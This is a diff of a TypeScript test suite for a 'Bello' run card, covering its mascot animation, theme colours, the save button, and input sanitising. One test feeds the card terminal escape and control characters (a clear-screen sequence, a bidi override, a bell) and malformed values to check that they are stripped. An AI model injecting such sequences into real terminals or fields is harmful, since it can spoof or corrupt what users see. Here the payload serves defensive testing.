-    const rows = await band.rows()
-    return [...rows.slice(5, 8), rows.at(-1)!.split(']')[0]]
-  }
-  expect(await shown()).toEqual([...ON, ' ', '[ Turn it off '])
+  const shown = async () => (await band.rows()).slice(10)
+  expect(await shown()).toEqual(ON)
   save(false)
   await at.look()
-  expect(await shown()).toEqual([...OFF, ' ', '[ Turn it on '])
+  expect(await shown()).toEqual(OFF)
   // Bello says that it saved, and the file says something else.
   at.keeps = false
   await band.press({ key: 'saver' })
   await at.clock.advance(100)
-  expect([await shown(), at.saves.length]).toEqual([[...OFF, ' ', '[ Turn it on '], 1])
+  expect([await shown(), at.saves.length]).toEqual([OFF, 1])
   // Refused, and then saved by someone else.
   at.save = async () => ({ exitCode: 1, stdout: '- error [run] Bello run active: …' })
   await band.press({ key: 'saver' })
   await at.clock.advance(100)
-  expect(await shown()).toEqual([...OFF, '         not saved: Bello run active', '[ Turn it on '])
+  expect(await shown()).toEqual([OFF[0], 'Not saved: Bello run active.', OFF[1]])
   save(true)
   await at.look()
-  expect(await shown()).toEqual([...ON, ' ', '[ Turn it off '])
+  expect(await shown()).toEqual(ON)
 })
 
 test('settings that are missing, strange, too big or a link count as off', async ($, on) => {
@@ -427,7 +547,7 @@ test('settings that are missing, strange, too big or a link count as off', async
   }
   for (const odd of [{ '.supervisor': { isLink: true } }, { 'run_line.json': { isLink: true } }, { 'run_line.json': { size: 64 * 1024 + 1 } }]) {
     await isOn(saved, odd)
-    expect((await band.rows())[0]).toBe('No Bello run to show in this project.')
+    expect((await band.rows())[1]).toEndWith('No Bello run to show in this project.')
   }
 })
 
@@ -445,77 +565,83 @@ test('the settings are read only when a finished run names a saver of ours', asy
   expect(at.read.at(-1)).toBe('config.json')
 })
 
-test('the mascot jumps when a run ends, then stands and blinks, and moves only while the card is open', async ($, on) => {
+test('the mascot types while his run goes on, and only while the card is open', async ($, on) => {
   const at = session(on)
+  const during = async (ms: number) => {
+    at.blits.length = 0
+    await at.clock.advance(ms)
+    return at.blits.map(blit => blit.cells)
+  }
   at.write(RUNNING)
   await begin($)
   await mountBand($)
-  await at.clock.advance(3000)
-  expect(at.blits).toHaveLength(0)
+  expect(await during(1500)).toEqual([])
   await command($)
-  await at.clock.advance(1000)
-  expect(at.blits.length).toBeGreaterThan(4)
-  expect(at.blits.length).toBeLessThan(9)
+  const pictures = await during(1000)
+  expect(pictures).toHaveLength(5)
   expect(at.blits[0]).toMatchObject({ requestId: 'above-prompt', key: 'mascot' })
-  const typing = new Set(at.blits.map(blit => blit.cells))
+  expect(pictures.map(cells => pictures.indexOf(cells))).toEqual([0, 1, 0, 1, 0])
+  at.write({ ...RUNNING, doing: 'paused' })
+  await at.look()
+  expect(await during(1500)).toEqual([])
   at.write(DONE)
   await at.look()
-  at.blits.length = 0
-  await at.clock.advance(1500)
-  const jumping = new Set(at.blits.map(blit => blit.cells))
-  expect([jumping.size, [...jumping].some(cells => typing.has(cells))]).toEqual([2, false])
-  await at.clock.advance(1000)
-  at.blits.length = 0
-  await at.clock.advance(11000)
-  expect(at.blits.length).toBeGreaterThan(3) // a blink now and then
-  expect(at.blits.length).toBeLessThan(9)
+  expect(await during(1500)).toEqual([])
+  at.write(RUNNING)
+  await at.look()
+  expect(await during(1000)).not.toEqual([])
   await command($)
-  at.blits.length = 0
-  await at.clock.advance(5000)
-  expect(at.blits).toHaveLength(0)
+  expect(await during(1000)).toEqual([])
 })
 
-test('the mascot stands still for a person who asked for less motion', async ($, on) => {
+test('the mascot sits still for a person who asked for less motion', async ($, on) => {
   const at = session(on)
-  at.write(DONE)
+  at.write(RUNNING)
   await begin($)
   const band = await mountBand($)
   await command($)
   await band.ui.setMotionReduced(true)
   at.blits.length = 0
   await at.clock.advance(6000)
-  expect(at.blits.length).toBeLessThan(2)
+  expect(at.blits).toEqual([])
 })
 
-for (const [theme, coder, edge] of [['dark-daltonized', '#e8fcff', undefined], ['light', '#0b3b4a', undefined], ['auto', '#e8fcff', '#0a2328']]) {
-  test(`the bar can be seen in the theme ${theme}`, async ($, on) => {
+for (const [theme, colours] of [['dark-daltonized', ['#2b3036', '#88eeee', '#223335']], ['light', ['#e6eaec', '#88eeee', '#e0f5f8']], ['auto', ['#2b3036', '#88eeee', '#223335']]] as [string, string[]][]) {
+  test(`the steps can be seen in the theme ${theme}`, async ($, on) => {
     const at = session(on, { theme })
     at.write(DONE)
     await begin($)
     const band = await mountBand($)
     await command($)
-    const first = await band.find({ type: 'Text', text: /^▄{32}$/ })
-    expect([first.props.color, first.props.backgroundColor]).toEqual([coder, edge])
+    const drawn = (await band.ui.findAll({ type: 'Box' })).map((box: any) => box.props.backgroundColor)
+    expect(drawn.filter(Boolean)).toEqual(colours)
   })
 }
 
 test('the file cannot bring a command, a control character or a strange number into the card', async ($, on) => {
   const at = session(on)
   const evil = '\u001b[2J\u202eno\nw\u0007'
-  at.write({
-    ...DONE, wrote: evil, checked: 7, checks: { toString: 'x' }, time: evil, saving: { ...SAVING, percent: 1e9 },
-    saver: { name: 'kitchen sink', percent: 9, note: '', command: 'bello --log-distiller' },
-    costs: [{ role: 'boss', share: 0.5, amount: evil }, { role: 'coder', share: 0.5, amount: evil }, { role: 'rest', share: -1, amount: '$1' }],
-  })
   await begin($)
   const band = await mountBand($)
   await command($)
-  const rows = (await band.rows()).filter(row => row.trim())
-  expect(rows.join('')).not.toMatch(/[\p{Cc}\p{Cf}]/u)
-  expect(rows).toEqual([
-    `bello  done${' '.repeat(46)}[2Jnow`, RULE, 'models   [2Jnow wrote it', '▄'.repeat(63), '■ coder [2Jnow', '[ Open the map ]  [ Close ]',
-    'bello  done in [2Jnow   /bello',
-  ])
+  const drawn = async (run: object) => {
+    at.write(run, 1)
+    await at.look()
+    const rows = await band.rows()
+    expect(rows.join('')).not.toMatch(/[\p{Cc}\p{Cf}]/u)
+    return rows
+  }
+  const saver = { name: 'kitchen sink', percent: 9, note: '', command: 'bello --log-distiller' }
+  const steps = [{ ...WITHOUT, name: evil }, { ...THIS, amount: evil }, { ...NEXT, amount: '$0' }]
+  const rows = await drawn({ ...DONE, said: evil, time: evil, saving: { ...SAVING, percent: 1e9 }, saver, steps })
+  expect(rows.slice(-4)).toEqual(['[2Jnow', BUTTONS, '', 'bello  done in [2Jnow   /bello'])
+  expect(rows.filter(row => /without|next|\$/.test(row))).toEqual([])
+  for (const wrong of [{ steps: 'all' }, { steps: [null, 5, {}] }, { steps: [{ ...THIS, share: 7 }] }, { steps: [{ ...THIS, share: {} }] }, { steps: [WITHOUT, NEXT] }]) {
+    expect((await drawn({ ...DONE, ...wrong })).join('')).not.toMatch(/\$|Turn it/)
+  }
+  for (const stretches of ['all', [null, 5, {}], [{ name: evil, since: -5 }, { name: 'code', since: 1e300 }, { name: 'review', since: 'x' }], Array(1000).fill({ name: 'code', since: 9 })]) {
+    expect((await drawn({ ...RUNNING, seconds: 1e300, stretches })).join('')).toContain(RUNNING.said)
+  }
 })
 
 test('only a saver of ours with a whole number of per cent gets a button', async ($, on) => {
@@ -528,7 +654,7 @@ test('only a saver of ours with a whole number of per cent gets a button', async
   for (const wrong of [{ name: 'Log distiller' }, { name: 'constructor' }, { name: ['log distiller'] }, { percent: 0 }, { percent: 100 }, { percent: 9.5 }, { percent: '9' }]) {
     at.write({ ...DONE, saver: { ...DONE.saver, ...wrong } }, 1)
     await at.look()
-    expect((await band.rows()).filter(row => /next|Turn it/.test(row))).toEqual([])
+    expect((await band.rows()).filter(row => /next run|test logs|Turn it/.test(row))).toEqual([])
   }
 })
 
@@ -550,14 +676,17 @@ for (const [name, code, told] of [
   })
 }
 
-test('the desktop app gets the same card with the mascot as a picture', async ($, on) => {
+test('the desktop app gets the same card with the pixels as a picture', async ($, on) => {
   const at = session(on)
-  at.write(DONE)
+  at.write(RUNNING)
   await begin($, 'desktop')
   const band = await mountBand($, { surface: 'desktop' })
   await command($)
-  expect((await band.find({ type: 'Svg' })).props.source).toStartWith('<svg ')
-  expect(await band.rows()).toContain('saved    33%  $5.90 instead of $8.80')
+  const { source, alt } = (await band.find({ type: 'Svg' })).props
+  expect([source.slice(0, 5), alt]).toEqual(['<svg ', RUNNING.said])
+  at.write(DONE)
+  await at.look()
+  expect((await band.rows()).filter(row => /\$|run/.test(row)).join('\n')).toMatch(/\$8\.80\n.*\$5\.90 +<svg> +about \$5\.37\n.*this run.* next run/)
   await at.clock.advance(3000)
   expect(at.blits).toEqual([])
 })
